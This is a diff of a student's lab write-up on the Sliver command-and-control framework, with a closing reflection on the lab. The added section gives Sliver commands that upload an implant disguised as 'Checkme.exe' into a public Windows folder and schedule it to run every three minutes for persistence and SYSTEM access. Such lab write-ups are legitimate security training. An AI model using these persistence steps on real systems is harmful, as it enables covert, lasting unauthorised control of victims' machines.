@@ -155,4 +155,35 @@ The output should look something like this:
 
 ![image](https://github.com/user-attachments/assets/604b9f2c-afda-43bc-913c-af63a6f6f059)
 
-Now it's time to add the configuration to actually run imp1.exe but in this case we're going to upload another schedule a task for it
+Now it's time to add the configuration to run imp1.exe but in this case, we're going to upload another schedule task for it which can be done by running the following commands:
+
+```
+upload '/var/www/html/files/implant.exe' 'C:\Users\Public\Downloads\Checkme.exe'
+
+execute -o schtasks /Create /F /SC MINUTE /MO 3 /ST 18:00 /TN CheckMe /TR C:\Users\Public\Downloads\Checkme.exe
+``` 
+
+Upload:
+
+![image](https://github.com/user-attachments/assets/9e761783-0690-4d04-9386-5d7cd534b454)
+
+Deliverable 4.2:
+
+https://github.com/user-attachments/assets/bdda3d71-0739-4de5-951c-694cf330fb84
+
+Getting system:
+
+![image](https://github.com/user-attachments/assets/48d7cee4-71a4-47d1-a194-833040310edd)
+
+Once we run the command above there will be another session that opens up and we can now gain authoritative access.
+
+Deliverable 4.3:
+
+![image](https://github.com/user-attachments/assets/0eb9aa1c-f35d-4169-af5c-c63036db82a8)
+
+***
+# Reflection
+
+Overall, this was a pretty simple lab where I ran into very few roadblocks. In fact, the only time I had issues was when I was getting the new IP address on the Kali box working so I could connect to the Internet. Because of that experience, I know that I should really try to familiarize myself with the VyOS environment because I've had a lot of issues with it in the past.
+
+Otherwise, this lab was nothing but beneficial. I genuinely really enjoy the Sliver software despite its quirks. Everything was easy to understand and I was able to grasp all of the information with ease. It was also something that I had never used previously so it was really fun to just mess with something new and gain a new skill.
